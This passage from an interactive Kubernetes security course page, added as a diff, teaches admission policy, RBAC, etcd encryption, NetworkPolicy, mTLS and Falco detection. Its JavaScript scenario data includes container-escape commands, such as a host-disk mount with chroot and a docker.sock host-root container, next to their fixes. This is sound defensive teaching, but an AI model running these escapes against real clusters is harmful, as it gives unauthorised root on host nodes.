+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / CLI</span><span class="cf">k8s-audit-psa-kubebench.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Enforce Pod Security Admission RESTRICTED profile on the production namespace</span>
+<span class="fn">kubectl</span> label ns prod \
+  pod-security.kubernetes.io/enforce=restricted \
+  pod-security.kubernetes.io/audit=restricted \
+  pod-security.kubernetes.io/warn=restricted --overwrite
+
+<span class="cm"># 2. Audit effective permissions of a ServiceAccount &amp; flag overly broad RBAC</span>
+<span class="fn">kubectl</span> auth can-i --list --as=system:serviceaccount:prod:webapp-sa -n prod
+<span class="fn">kubectl</span> get clusterrolebindings -o wide | grep -E <span class="st">'cluster-admin|edit|admin'</span>
+
+<span class="cm"># 3. Audit the cluster against the CIS Kubernetes Benchmark</span>
+<span class="fn">kube-bench</span> run --targets master,node,policies</pre></div>
+  </div>
+
+  <div class="prose">
+    <h4>Choosing a Kubernetes Policy-as-Code Engine &amp; Encrypting <code>etcd</code></h4>
+    <p>These four admission engines are commonly compared when designing enterprise cluster governance:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Policy Engine</th><th>Language</th><th>Mutate / Generate?</th><th>Key Advantage</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><strong>Pod Security Admission (PSA)</strong></td><td>Namespace labels</td><td>No (built-in)</td><td>Free, zero webhook latency, official PSS <code>restricted</code> standard.</td></tr>
+      <tr><td><strong>Kyverno</strong></td><td>Declarative YAML</td><td><strong>Yes + verifyImages</strong></td><td>K8s-engineer friendly; injects defaults &amp; verifies Cosign signatures.</td></tr>
+      <tr><td><strong>OPA Gatekeeper</strong></td><td>Rego</td><td>Limited mutation</td><td>Highly expressive; one shared language across Terraform/API/K8s.</td></tr>
+      <tr><td><strong>ValidatingAdmissionPolicy</strong></td><td>CEL (native K8s)</td><td>No</td><td>Runs in-process inside <code>kube-apiserver</code> — zero webhook-outage risk!</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">YAML</span><span class="cf">etcd-encryption-config-kmsv2.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># Encrypt Kubernetes Secrets at rest in etcd using the KMS v2 provider (envelope encryption!)</span>
+<span class="kw">apiVersion</span>: apiserver.config.k8s.io/v1
+<span class="kw">kind</span>: EncryptionConfiguration
+<span class="kw">resources</span>:
+  - <span class="kw">resources</span>: [<span class="st">"secrets"</span>, <span class="st">"configmaps"</span>]
+    <span class="kw">providers</span>:
+      - <span class="kw">kms</span>:
+          <span class="kw">apiVersion</span>: v2
+          <span class="kw">name</span>: corp-kms-provider
+          <span class="kw">endpoint</span>: unix:///var/run/kmsplugin/socket.sock
+          <span class="kw">timeout</span>: <span class="st">"3s"</span>
+      - <span class="kw">identity</span>: {}  <span class="cm"># read-only fallback for legacy data until migration completes</span></pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Summary &amp; Lab — 2.3 K8s RBAC, PSS Restricted &amp; OPA/Kyverno</h3>
+    <ul>
+      <li>Layer defenses at <code>kube-apiserver</code>: OIDC AuthN → <strong>least-privilege RBAC</strong> → <strong>PSA <code>restricted</code></strong> → <strong>Kyverno / OPA Gatekeeper</strong> → <strong>etcd at-rest encryption</strong>.</li>
+      <li>Remember: default Kubernetes <code>Secret</code> objects are only <strong>Base64</strong>-encoded — enable KMS <code>EncryptionConfiguration</code> and move the source of truth to Vault / External Secrets Operator.</li>
+      <li>Audit indirect permissions such as <code>pods/exec</code>, <code>secrets list</code>, <code>impersonate</code>, and <code>bind</code>, not just <code>cluster-admin</code>.</li>
+      <li><strong>Self-Lab:</strong> Use the calculator above to bring the score from <code>100</code> down to <code>0</code> until the badge switches to <code>PSS: RESTRICTED</code>. Open the <strong>Kyverno Policy</strong> and <strong>OPA / Rego</strong> tabs, then copy and compare how both engines block the same manifest.</li>
+    </ul>
+  </div>
+</div><!-- /pc2c -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.4 K8S NETWORKPOLICY, MTLS SERVICE MESH & FALCO 0.45.2 EBPF
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2d">
+  <div class="subtit"><span class="ac">2.4</span> K8s NetworkPolicy, mTLS Service Mesh &amp; Falco 0.45.2 eBPF <span class="subid">// zero-trust pod traffic · cilium/istio · modern_ebpf</span></div>
+
+  <div class="prose">
+    <p>By default, Kubernetes uses a <em>flat network</em> model: <strong>every pod in any namespace can freely reach every other pod</strong>. If a web container in namespace <code>prod</code> suffers RCE or a leftover debugging pod in namespace <code>dev</code> is forgotten, an attacker can immediately scan databases in namespace <code>data</code> or payment services in namespace <code>pci</code> with zero friction! To cut off lateral movement, apply a <strong>default-deny <code>NetworkPolicy</code></strong> (<code>Ingress</code> + <code>Egress</code>), then reopen only the exact ports and pod labels actually needed (including DNS port <code>53/UDP</code>).</p>
+    <p><strong>Critical CNI Note:</strong> A <code>NetworkPolicy</code> object is purely an API declaration! If the cluster runs a basic CNI such as <strong>Flannel</strong>, those rules are <em>silently ignored</em> without any error message. You must use a policy-enforcing CNI such as <strong>Calico</strong> or <strong>Cilium (eBPF-based)</strong>. For cryptographic service identity and pod-to-pod encryption (L7), pair it with a <strong><code>STRICT</code> mTLS Service Mesh</strong> (Istio / Cilium / Linkerd) backed by <strong>SPIFFE</strong> identities (<code>spiffe://cluster.local/ns/prod/sa/order-api</code>).</p>
+    <p>Finally, because not every attack stops at the network or build time, deploy <strong>Falco 0.45.2</strong> with the <strong><code>modern_ebpf</code></strong> driver (CO-RE — <em>Compile Once, Run Everywhere</em> with no crash-prone kernel module!). Falco consumes system call streams directly from the Linux kernel ring buffer in real time, enriches them with Kubernetes metadata (<code>k8s.pod.name</code>, <code>k8s.ns.name</code>, <code>container.image.repository</code>), and ships structured JSON alerts via <strong>Falcosidekick</strong> to your SOC SIEM.</p>
+  </div>
+
+  <!-- INTERACTIVE VIZ 3A: NEW K8s NetworkPolicy & mTLS Packet Flow Simulator -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Simulator A — K8s NetworkPolicy (L3/L4) &amp; mTLS Service Mesh (L7)</div>
+    <div class="viz-body">
+      <div class="pc2-form-row">
+        <div>
+          <label class="pc2-mini-lbl" for="pc2_net_src">Source Pod (Sender)</label>
+          <select id="pc2_net_src" class="pc2-select">
+            <option value="ingress">ingress-gw (ns: ingress)</option>
+            <option value="web" selected>web-frontend (ns: prod)</option>
+            <option value="api">order-api (ns: prod)</option>
+            <option value="rogue">rogue-debug (ns: dev · no mTLS cert!)</option>
+          </select>
+        </div>
+        <div>
+          <label class="pc2-mini-lbl" for="pc2_net_dst">Destination Pod (Target : Port)</label>
+          <select id="pc2_net_dst" class="pc2-select">
+            <option value="web:8080">web-frontend (ns: prod) :8080/TCP</option>
+            <option value="api:8080" selected>order-api (ns: prod) :8080/TCP</option>
+            <option value="db:5432">postgres-db (ns: data) :5432/TCP</option>
+            <option value="pay:8443">payments-svc (ns: pci) :8443/TCP</option>
+            <option value="dns:53">kube-dns (ns: kube-system) :53/UDP</option>
+          </select>
+        </div>
+        <button type="button" class="cs-pill-btn active" id="pc2_net_send" style="height:34px;">Test Packet Flow →</button>
+      </div>
+
+      <div class="pc2-chk-row">
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_deny" checked> <span>default-deny (Ingress+Egress)</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_dns" checked> <span>Allow Egress DNS :53/UDP</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_web" checked> <span>Allow Ingress→Web→API :8080</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_db" checked> <span>Allow API→Postgres :5432</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_mtls" checked> <span>Service Mesh mTLS STRICT (SPIFFE)</span></label>
+      </div>
+
+      <div class="pc2-canvas-wrap">
+        <canvas id="pc2_net_canvas" width="760" height="232" aria-label="Simulation of Kubernetes NetworkPolicy topology and pod-to-pod mTLS verification"></canvas>
+      </div>
+
+      <div class="pc2-verdict allow" id="pc2_net_verdict">
+        <div>
+          <div class="pc2-mini-lbl" style="margin-bottom:3px;">CNI / Service Mesh Enforcement Decision</div>
+          <div id="pc2_net_reason" style="font-size:12.4px;color:#e2e8f0;line-height:1.5;"></div>
+        </div>
+        <span id="pc2_net_badge" class="cs-badge-green">ALLOW (mTLS)</span>
+      </div>
+
+      <pre class="pc2-code-sm" id="pc2_net_yaml"></pre>
+    </div>
+  </div>
+
+  <!-- INTERACTIVE VIZ 3B: NEW Falco 0.45.2 eBPF Runtime Alert Console -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Simulator B — Falco 0.45.2 (modern_ebpf) Runtime Alert Console</div>
+    <div class="viz-body">
+      <div class="pc2-alert-grid" id="pc2_falco_grid">
+        <button type="button" class="pc2-alert-btn active" data-ev="shell">
+          <span class="cs-badge-amber">WARNING / P0</span>
+          <div class="pc2-alert-name">Terminal Shell in Pod (kubectl exec)</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="token">
+          <span class="cs-badge-red">CRITICAL</span>
+          <div class="pc2-alert-name">Read K8s ServiceAccount Token</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="bin">
+          <span class="cs-badge-red">ERROR / CRIT</span>
+          <div class="pc2-alert-name">Write Binary to /bin or /tmp</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="rev">
+          <span class="cs-badge-red">CRITICAL</span>
+          <div class="pc2-alert-name">Outbound Reverse Shell / Miner</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="sock">
+          <span class="cs-badge-red">CRITICAL</span>
+          <div class="pc2-alert-name">docker.sock Access / Sensitive Proc</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="pkg">
+          <span class="cs-badge-amber">WARNING</span>
+          <div class="pc2-alert-name">Package Mgr / Recon in Production</div>
+        </button>
+      </div>
+
+      <div class="pc2-panel" style="margin-top:0;">
+        <div style="display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;margin-bottom:10px;">
+          <div style="font-family:'IBM Plex Mono',monospace;font-size:12.4px;font-weight:700;color:var(--text);" id="pc2_f_title"></div>
+          <span id="pc2_f_mitre" class="cs-badge-purple"></span>
+        </div>
+        <div class="cs-split-2" style="margin-bottom:10px;">
+          <div>
+            <span class="pc2-mini-lbl">1. Syscall Trace (modern_ebpf Ring Buffer)</span>
+            <pre class="pc2-code-sm" id="pc2_f_syscall"></pre>
+          </div>
+          <div>
+            <span class="pc2-mini-lbl">2. Matching Falco 0.45.2 YAML Rule</span>
+            <pre class="pc2-code-sm" id="pc2_f_rule"></pre>
+          </div>
+        </div>
+        <span class="pc2-mini-lbl">3. JSON Output to Falcosidekick / SIEM &amp; SOC Response</span>
+        <pre class="pc2-code-sm" id="pc2_f_json"></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / YAML</span><span class="cf">istio-mtls-and-falco-0.45.2.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Deploy Falco 0.45.2 via Helm using the modern_ebpf driver (no kernel module!)</span>
+<span class="fn">helm</span> upgrade --install falco falcosecurity/falco \
+  --namespace falco --create-namespace \
+  --set driver.kind=modern_ebpf \
+  --set falcosidekick.enabled=true \
+  --set falcosidekick.config.webhook.address=https://siem-ingest.example.internal/falco
+
+<span class="cm"># 2. Istio PeerAuthentication mTLS STRICT per namespace (reject plaintext pod-to-pod traffic!)</span>
+<span class="kw">apiVersion</span>: security.istio.io/v1
+<span class="kw">kind</span>: PeerAuthentication
+<span class="kw">metadata</span>:
+  <span class="kw">name</span>: prod-mtls-strict
+  <span class="kw">namespace</span>: prod
+<span class="kw">spec</span>:
+  <span class="kw">mtls</span>:
+    <span class="kw">mode</span>: STRICT
+
+<span class="cm"># 3. Clean Falco rule tuning (append exception list — DO NOT disable the global rule!)</span>
+- <span class="kw">list</span>: allowed_k8s_token_readers
+  <span class="kw">items</span>: [app, envoy, vault-agent]
+  <span class="kw">append</span>: <span class="nm">true</span></pre></div>
+  </div>
+
+  <div class="callout danger">
+    <div class="cico"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 18v-6a5 5 0 1 1 10 0v6"/><path d="M5 21a1 1 0 0 0 1 1h12a1 1 0 0 0 1-1v-1a2 2 0 0 0-2-2H7a2 2 0 0 0-2 2z"/><path d="M21 12h1"/><path d="M18.5 4.5 18 5"/><path d="M2 12h1"/><path d="M12 2v1"/><path d="m4.929 4.929.707.707"/></svg></div>
+    <div class="ctxt">
+      <strong>4 Mandatory P0 Alerts for Falco 0.45.2 &amp; Pod Forensics Principles</strong>
+      Prioritize P0 alerts for: 1) interactive shells (<code>kubectl exec</code>) in production namespaces, 2) reads of <code>/var/run/secrets/kubernetes.io/...</code> by non-allowlisted processes, 3) new binary writes to <code>/bin</code> or <code>/tmp</code>, and 4) creation of <code>privileged</code> pods or daemon-socket connections. <strong>Incident Response Warning:</strong> before running <code>kubectl delete pod</code> directly, isolate the pod using a quarantine <code>NetworkPolicy</code> label, then collect logs, process lists, and filesystem diffs first so attacker evidence is not destroyed!
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Comparing CNIs, Service Meshes &amp; Falco 0.45.2 Driver Evolution</h4>
+    <p>Make sure your networking and kernel telemetry stack matches the Zero-Trust enforcement needs of production clusters:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Component</th><th>Enforces NetworkPolicy?</th><th>L7 mTLS / Observability</th><th>Operational Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><strong>Flannel</strong></td><td><span class="cs-badge-red">NO</span></td><td>None</td><td>Basic overlay only — never use in production without L3/L4 policy enforcement!</td></tr>
+      <tr><td><strong>Calico</strong></td><td><span class="cs-badge-green">YES</span> (iptables/eBPF)</td><td>Optional</td><td>Stable &amp; mature for cross-namespace GlobalNetworkPolicy.</td></tr>
+      <tr><td><strong>Cilium (eBPF)</strong></td><td><span class="cs-badge-green">YES</span> (eBPF L3–L7)</td><td><strong>Hubble + WireGuard/mTLS</strong></td><td>High performance without long iptables chain overhead.</td></tr>
+      <tr><td><strong>Istio Sidecar / Ambient</strong></td><td>Complements CNI</td><td><strong>SPIFFE mTLS STRICT</strong></td><td>Ambient mode removes per-pod Envoy sidecars (lower RAM usage!).</td></tr>
+    </tbody>
+  </table>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Falco 0.45.2 Driver</th><th>Kernel Mechanism</th><th>Risks &amp; Prerequisites</th><th>Recommendation</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><strong><code>modern_ebpf</code> (CO-RE)</strong></td><td>Single eBPF ring buffer directly in the kernel.</td><td>Linux kernel &gt;= 5.8 (BTF enabled); no header compilation!</td><td><span class="cs-badge-green">BEST DEFAULT</span> (EKS/GKE/AKS).</td></tr>
+      <tr><td>Legacy eBPF Probe</td><td>Classic eBPF bytecode with per-CPU buffers.</td><td>Needs kernel headers/driverloader on kernel upgrades.</td><td>Fallback only for older kernel nodes (&lt;5.8).</td></tr>
+      <tr><td>Kernel Module (<code>.ko</code>)</td><td>Kernel module loaded via <code>insmod</code>.</td><td>Blocked on many managed/immutable OSes (Bottlerocket/COS).</td><td>Avoid in modern cloud environments.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">YAML</span><span class="cf">soc-quarantine-netpol-and-cilium-l7.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Emergency quarantine for a compromised pod (add label quarantine=true — preserve forensic evidence!)</span>
+<span class="kw">apiVersion</span>: networking.k8s.io/v1
+<span class="kw">kind</span>: NetworkPolicy
+<span class="kw">metadata</span>: { <span class="kw">name</span>: quarantine-pod-isolate, <span class="kw">namespace</span>: prod }
+<span class="kw">spec</span>:
+  <span class="kw">podSelector</span>: { <span class="kw">matchLabels</span>: { <span class="kw">quarantine</span>: <span class="st">"true"</span> } }
+  <span class="kw">policyTypes</span>: [<span class="st">"Ingress"</span>, <span class="st">"Egress"</span>]   <span class="cm"># 0 ingress &amp; 0 egress = sever C2 &amp; lateral movement!</span>
+
+<span class="cm"># 2. Cilium L7 policy example: web-frontend may only send HTTP GET /orders to order-api</span>
+<span class="kw">apiVersion</span>: cilium.io/v2
+<span class="kw">kind</span>: CiliumNetworkPolicy
+<span class="kw">metadata</span>: { <span class="kw">name</span>: api-l7-get-only, <span class="kw">namespace</span>: prod }
+<span class="kw">spec</span>:
+  <span class="kw">endpointSelector</span>: { <span class="kw">matchLabels</span>: { <span class="kw">app</span>: order-api } }
+  <span class="kw">ingress</span>:
+    - <span class="kw">fromEndpoints</span>: [{ <span class="kw">matchLabels</span>: { <span class="kw">app</span>: web-frontend } }]
+      <span class="kw">toPorts</span>:
+        - <span class="kw">ports</span>: [{ <span class="kw">port</span>: <span class="st">"8080"</span>, <span class="kw">protocol</span>: TCP }]
+          <span class="kw">rules</span>: { <span class="kw">http</span>: [{ <span class="kw">method</span>: <span class="st">"GET"</span>, <span class="kw">path</span>: <span class="st">"^/orders(/.*)?$"</span> }] }</pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Summary &amp; Lab — 2.4 NetworkPolicy, mTLS &amp; Falco 0.45.2 eBPF</h3>
+    <ul>
+      <li>Ensure the cluster runs a policy-enforcing CNI (<strong>Calico</strong> or <strong>Cilium eBPF</strong>), enable <strong>default-deny Ingress/Egress</strong>, then allowlist DNS port <code>53/UDP</code> and explicit service paths.</li>
+      <li>Reinforce L3/L4 with <strong><code>STRICT</code> mTLS</strong> (SPIFFE identity + L7 <code>AuthorizationPolicy</code>) so an unknown pod without a valid workload certificate is rejected even on the same subnet.</li>
+      <li>Run <strong>Falco 0.45.2</strong> with the <strong><code>modern_ebpf</code></strong> driver for low-overhead syscall telemetry; tune alerts via <code>append</code> on <em>macros/lists</em> rather than disabling detection rules.</li>
+      <li><strong>Self-Lab:</strong> In Simulator A, test <code>rogue-debug (ns: dev) → payments-svc (ns: pci) :8443</code> with <em>default-deny</em> enabled and then disabled. Observe how the <strong>mTLS STRICT</strong> layer still blocks the uncertified pod even if a NetworkPolicy is accidentally omitted!</li>
+    </ul>
+  </div>
+</div><!-- /pc2d -->
+
+<script>
+(function () {
+  'use strict';
+
+  function ensureCanvasDPI(cv, W, H) {
+    if (typeof window.fixCanvasDPI === 'function') {
+      return window.fixCanvasDPI(cv, W, H);
+    }
+    var dpr = window.devicePixelRatio || 1;
+    cv.width = W * dpr;
+    cv.height = H * dpr;
+    cv.style.width = '100%';
+    cv.style.maxWidth = W + 'px';
+    cv.style.height = 'auto';
+    cv.style.aspectRatio = W + ' / ' + H;
+    cv._lw = W;
+    cv._lh = H;
+    var ctx = cv.getContext('2d');
+    ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+    return { ctx: ctx, W: W, H: H };
+  }
+
+  function roundRect(ctx, x, y, w, h, r) {
+    ctx.beginPath();
+    ctx.moveTo(x + r, y);
+    ctx.lineTo(x + w - r, y);
+    ctx.quadraticCurveTo(x + w, y, x + w, y + r);
+    ctx.lineTo(x + w, y + h - r);
+    ctx.quadraticCurveTo(x + w, y + h, x + w - r, y + h);
+    ctx.lineTo(x + r, y + h);
+    ctx.quadraticCurveTo(x, y + h, x, y + h - r);
+    ctx.lineTo(x, y + r);
+    ctx.quadraticCurveTo(x, y, x + r, y);
+    ctx.closePath();
+  }
+
+  /* ══════════════════════════════════════════════════════════════════ */
+  /* 2.1 — Container Escape & Isolation Ring Explorer                   */
+  /* ══════════════════════════════════════════════════════════════════ */
+  (function initEscape() {
+    var SCEN = {
+      priv: {
+        title: '--privileged (Full Capabilities + Host Devices)',
+        sev: 'CRITICAL ESCAPE',
+        broken: [1, 2, 3, 4],
+        mech: 'The --privileged flag grants nearly all Linux capabilities (including CAP_SYS_ADMIN), disables seccomp & AppArmor, and exposes /dev/sda*.\n\n# Inside a lab container:\nmkdir -p /mnt/host && mount /dev/sda1 /mnt/host\nchroot /mnt/host /bin/sh   # Instant root on the host node!',
+        fix: '- Set privileged: false on all production containers\n- Enforce namespace label pod-security.kubernetes.io/enforce=restricted\n- Add a Kyverno / OPA rule blocking privileged: true before etcd\n- Run as non-root UID 10001 + capabilities.drop: ["ALL"]'
+      },
+      sock: {
+        title: 'Mounting /var/run/docker.sock Into a Pod/Container',
+        sev: 'CRITICAL ESCAPE',
+        broken: [0, 4],
+        mech: 'The Docker/containerd daemon socket grants full root control over the host without any kernel exploit! An attacker simply spawns a new container mounting host "/".\n\ndocker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh',
+        fix: '- NEVER mount docker.sock or containerd.sock into a pod\n- For CI image builds, use rootless BuildKit / Kaniko / rootless Podman\n- Block hostPath mounts via Pod Security Standards Restricted & Kyverno'
+      },
+      hostpid: {
+        title: 'hostPID: true + CAP_SYS_PTRACE',
+        sev: 'HIGH ESCAPE',
+        broken: [1, 4],
+        mech: 'hostPID: true exposes every host node process in /proc/. Combined with CAP_SYS_PTRACE or /proc/<pid>/environ reads, an attacker injects shellcode into root host processes or steals ENV secrets from other pods.',
+        fix: '- Set hostPID: false, hostIPC: false, hostNetwork: false\n- Drop CAP_SYS_PTRACE via capabilities.drop: ["ALL"]\n- Enable seccompProfile: RuntimeDefault (blocks ptrace & process_vm_writev)'
+      },
+      cgroup: {
+        title: 'CAP_SYS_ADMIN + cgroup v1 release_agent Escape',
+        sev: 'CRITICAL ESCAPE',
+        broken: [1, 2, 4],
+        mech: 'Classic technique (Felix Wilhelm): with CAP_SYS_ADMIN, an attacker mounts the rdma/memory cgroup v1 controller, registers a script in release_agent, and triggers process exit so the HOST KERNEL executes the script as root!',
+        fix: '- Migrate Linux nodes to unified cgroups v2 (no release_agent mechanism)\n- Drop CAP_SYS_ADMIN & block mount/unshare syscalls via Seccomp-BPF\n- Enforce AppArmor/SELinux to restrict access to /sys/fs/cgroup'
+      },
+      netraw: {
+        title: 'hostNetwork: true + CAP_NET_RAW / CAP_NET_ADMIN',
+        sev: 'HIGH LATERAL',
+        broken: [1, 4],
+        mech: 'The container shares the host node network stack. With CAP_NET_RAW/ADMIN, an attacker can perform ARP spoofing, sniff traffic from co-located pods, or alter node iptables/routes.',
+        fix: '- Set hostNetwork: false & drop CAP_NET_RAW (unneeded for typical web apps)\n- Enforce mTLS STRICT between pods so sniffing yields no plaintext\n- Apply default-deny NetworkPolicy (Calico / Cilium)'
+      },
+      runc: {
+        title: 'Runtime Escape: CVE-2024-21626 (runc Leaked File Descriptor)',
+        sev: 'CRITICAL CVE',
+        broken: [4],
+        mech: 'A bug in runc (< 1.1.12) leaks an internal file descriptor pointing to a host directory (/sys/fs/cgroup) into the container via WORKDIR /proc/self/fd/7 — escaping the mount namespace even without privileged!',
+        fix: '- Regularly patch runc (>= 1.1.12), containerd, and worker node Linux kernels\n- Run high-risk workloads in gVisor / Kata / Firecracker sandboxes\n- Deploy Falco 0.45.2 to detect suspicious traversal into /proc/self/fd/'
+      }
+    };
+
+    function render(key) {
+      var s = SCEN[key];
+      if (!s) return;
+      document.getElementById('pc2_esc_title').textContent = s.title;
+      document.getElementById('pc2_esc_sev').textContent = s.sev;
+      document.getElementById('pc2_esc_mech').textContent = s.mech;
+      document.getElementById('pc2_esc_fix').textContent = s.fix;
+
+      for (var i = 0; i < 5; i++) {
+        var r = document.getElementById('pc2_ring_' + i);
+        var st = document.getElementById('pc2_rst_' + i);
+        var isBroken = s.broken.indexOf(i) !== -1;
+        if (r) {
+          r.setAttribute('stroke', isBroken ? '#f87171' : '#4ade80');
+          r.setAttribute('fill', isBroken ? 'rgba(248,113,113,0.14)' : '#131622');
+          r.setAttribute('stroke-width', isBroken ? '2.8' : '1.6');
+        }
+        if (st) {
+          st.textContent = isBroken ? 'BYPASSED' : 'HOLD';
+          st.setAttribute('fill', isBroken ? '#fca5a5' : '#86efac');
+        }
+      }
+      var btns = document.querySelectorAll('#pc2_esc_btns .cs-pill-btn');
+      for (var j = 0; j < btns.length; j++) btns[j].classList.toggle('active', btns[j].getAttribute('data-esc') === key);
+    }
+
+    var btns = document.querySelectorAll('#pc2_esc_btns .cs-pill-btn');
+    for (var i = 0; i < btns.length; i++) btns[i].addEventListener('click', function () { render(this.getAttribute('data-esc')); });
+    render('priv');
+  })();
+
+  /* ══════════════════════════════════════════════════════════════════ */
+  /* 2.3 — Upgraded K8s Hardening Calc + YAML / RBAC / Kyverno / Rego   */
+  /* ══════════════════════════════════════════════════════════════════ */
+  (function initK8sCalc() {
+    var CTRLS = [
+      { key: 'nonroot', id: 'pc2_c_nonroot', weight: 14 },
+      { key: 'rofs',    id: 'pc2_c_rofs',    weight: 12 },
+      { key: 'dropall', id: 'pc2_c_dropall', weight: 16 },
+      { key: 'nope',    id: 'pc2_c_nope',    weight: 14 },
+      { key: 'seccomp', id: 'pc2_c_seccomp', weight: 10 },
+      { key: 'nohost',  id: 'pc2_c_nohost',  weight: 18 },
+      { key: 'rbac',    id: 'pc2_c_rbac',    weight: 10 },
+      { key: 'digest',  id: 'pc2_c_digest',  weight: 6  }
+    ];
+    var activeTab = 'pod';
+
+    function buildPodYaml(s) {
+      var L = [
+        'apiVersion: v1',
+        'kind: Pod',
+        'metadata:',
+        '  name: example-webapp',
+        '  namespace: prod',
+        '  labels: { app: webapp }',
+        'spec:',
+        '  serviceAccountName: webapp-sa',
+        '  automountServiceAccountToken: ' + (s.rbac ? 'false' : 'true  # [RISK] API token auto-mounted!'),
+        '  hostPID: ' + (s.nohost ? 'false' : 'true   # [CRITICAL] exposes host node processes!'),
+        '  hostNetwork: ' + (s.nohost ? 'false' : 'true  # [HIGH] shares node network stack!')
+      ];
+      if (s.nonroot || s.seccomp) {
+        L.push('  securityContext:');
+        if (s.nonroot) {
+          L.push('    runAsNonRoot: true');
+          L.push('    runAsUser: 10001');
+          L.push('    runAsGroup: 10001');
+        }
+        if (s.seccomp) {
+          L.push('    seccompProfile: { type: RuntimeDefault }');
+        }
+      } else {
+        L.push('  # [RISK] runAsNonRoot & seccompProfile not yet configured');
+      }
+      L.push('  containers:');
+      L.push('    - name: webapp');
+      L.push('      image: ' + (s.digest ? 'ghcr.io/example-corp/webapp@sha256:0000exampledigest' : 'ghcr.io/example-corp/webapp:latest  # [RISK] mutable tag!'));
+      L.push('      securityContext:');
+      L.push('        privileged: ' + (s.nohost ? 'false' : 'true  # [CRITICAL] container escape risk!'));
+      L.push('        allowPrivilegeEscalation: ' + (s.nope ? 'false' : 'true  # [HIGH] setuid escalation!'));
+      L.push('        readOnlyRootFilesystem: ' + (s.rofs ? 'true' : 'false # [MED] allows dropping binaries into /bin'));
+      if (s.dropall) {
+        L.push('        capabilities:');
+        L.push('          drop: ["ALL"]');
+      } else {
+        L.push('        # [HIGH] capabilities not dropped (ALL)');
+      }
+      if (s.digest) {
+        L.push('      resources:');
+        L.push('        requests: { cpu: "100m", memory: "128Mi" }');
+        L.push('        limits:   { cpu: "500m", memory: "256Mi" }');
+      }
+      var vm = [], vols = [];
+      if (s.rofs) {
+        vm.push('        - { name: tmp-vol, mountPath: /tmp }');
+        vols.push('    - { name: tmp-vol, emptyDir: { sizeLimit: 64Mi } }');
+      }
+      if (!s.nohost) {
+        vm.push('        - { name: docker-sock, mountPath: /var/run/docker.sock } # [CRITICAL]');
+        vols.push('    - { name: docker-sock, hostPath: { path: /var/run/docker.sock } }');
+      }
+      if (vm.length) {
+        L.push('      volumeMounts:');
+        for (var i = 0; i < vm.length; i++) L.push(vm[i]);
+        L.push('  volumes:');
+        for (var j = 0; j < vols.length; j++) L.push(vols[j]);
+      }
+      return L.join('\n');
+    }
+
+    function buildRbacYaml(s) {
+      if (!s.rbac) {
+        return [
+          '# [CRITICAL RISK] Over-privileged RBAC ClusterRoleBinding!',
+          'apiVersion: rbac.authorization.k8s.io/v1',
+          'kind: ClusterRoleBinding',
+          'metadata: { name: webapp-admin-binding }',
+          'subjects:',
+          '  - { kind: ServiceAccount, name: webapp-sa, namespace: prod }',
+          'roleRef:',
+          '  kind: ClusterRole',
+          '  name: cluster-admin  # If pod suffers RCE -> entire cluster falls!',
+          '  apiGroup: rbac.authorization.k8s.io'
+        ].join('\n');
+      }
+      return [
+        '# [HARDENED] Least-Privilege Namespaced Role + automount off',
+        'apiVersion: v1',
+        'kind: ServiceAccount',
+        'metadata: { name: webapp-sa, namespace: prod }',
+        'automountServiceAccountToken: false',
+        '---',
+        'apiVersion: rbac.authorization.k8s.io/v1',
+        'kind: Role',
+        'metadata: { name: webapp-read-config, namespace: prod }',
+        'rules:',
+        '  - apiGroups: [""]',
+        '    resources: ["configmaps"]',
+        '    resourceNames: ["webapp-public-cfg"]',
+        '    verbs: ["get"]',
+        '---',
+        'apiVersion: rbac.authorization.k8s.io/v1',
+        'kind: RoleBinding',
+        'metadata: { name: webapp-read-binding, namespace: prod }',
+        'subjects: [{ kind: ServiceAccount, name: webapp-sa, namespace: prod }]',
+        'roleRef: { kind: Role, name: webapp-read-config, apiGroup: rbac.authorization.k8s.io }'
+      ].join('\n');
+    }
+
+    function buildKyvernoYaml(s) {
+      var L = [
